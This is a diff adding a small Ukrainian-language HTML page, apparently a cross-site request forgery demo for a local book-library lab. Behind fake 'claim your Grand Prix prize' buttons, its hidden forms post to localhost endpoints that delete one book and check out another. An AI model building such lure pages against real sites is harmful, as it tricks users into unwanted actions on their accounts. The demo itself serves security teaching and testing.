@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+    <meta charset="UTF-8">
+    <title>Виграй квитки на Гран-Прі!</title>
+</head>
+<body>
+    <h1>🏁 Виграй квитки на Гран-Прі!</h1>
+    <p>Натисни кнопку, щоб отримати приз.</p>
+
+    <!-- Форма A: приховано видаляє книгу id=1 -->
+    <form method="post" action="http://127.0.0.1:8000/delete.php">
+        <input type="hidden" name="id" value="1">
+        <button type="submit">Отримати приз (A)</button>
+    </form>
+
+    <!-- Форма B: приховано «видає» книгу id=2 через API -->
+    <form method="post" action="http://127.0.0.1:8000/api.php?resource=books&action=checkout&id=2">
+        <button type="submit">Підтвердити участь (B)</button>
+    </form>
+</body>
+</html>
